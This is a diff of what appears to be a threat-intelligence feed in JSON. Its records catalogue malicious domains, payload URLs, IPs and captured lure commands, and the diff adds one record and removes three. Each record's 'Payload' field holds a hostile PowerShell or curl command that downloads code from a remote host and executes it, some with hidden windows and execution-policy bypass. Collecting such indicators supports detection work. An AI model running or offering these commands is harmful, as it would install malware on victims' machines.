@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "www.synergos.srl",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "89.46.105.49"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxhcmb0h019x0oml1qy69j3q",
+    "ScannedAt": "2026-12-10T09:22:28.114000+00:00"
+  },
+  {
     "UrlDomain": "doudeche.com",
     "DeliveryUrl": [
       "likingdropout.site"
@@ -8118,71 +8142,5 @@
     ],
     "ReportId": "cmxelnih405ts0omlh53xfnp8",
     "ScannedAt": "2026-12-08T11:12:02.428000+00:00"
-  },
-  {
-    "UrlDomain": "beachsandy.com",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "195.179.237.246"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxehngmv05sm0oml3psqwtb3",
-    "ScannedAt": "2026-12-08T09:20:01.552000+00:00"
-  },
-  {
-    "UrlDomain": "securefileproof.date",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://securefileproof.date/xcv/loader.ps1"
-    ],
-    "IP": [
-      "172.67.199.85"
-    ],
-    "Related": [],
-    "Payload": "powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('https://securefileproof[.]date/xcv/loader.ps1')\" Press Win + R Ctrl + V...",
-    "ResolvedDownloadUrl": [
-      "https://securefileproof.date/xcv/loader.ps1"
-    ],
-    "ReportId": "cmxeh3n9805l80omlgqdh3z3n",
-    "ScannedAt": "2026-12-08T09:04:37.075000+00:00"
-  },
-  {
-    "UrlDomain": null,
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "http://192.168.91.130/payload/win22.txt"
-    ],
-    "IP": [
-      "161.118.211.157",
-      "192.168.91.130"
-    ],
-    "Related": [
-      {
-        "IP": "192.168.91.130",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "powershell -w hidden -ep bypass -c $url='http://192[.]168[.]91[.]130/payload/win22.txt'; iex (iwr $url -UseBasicParsing).Content",
-    "ResolvedDownloadUrl": [
-      "http://192.168.91.130/payload/win22.txt"
-    ],
-    "ReportId": "cmxeh2d9105kj0omlosdul43k",
-    "ScannedAt": "2026-12-08T09:03:37.368000+00:00"
   }
 ]
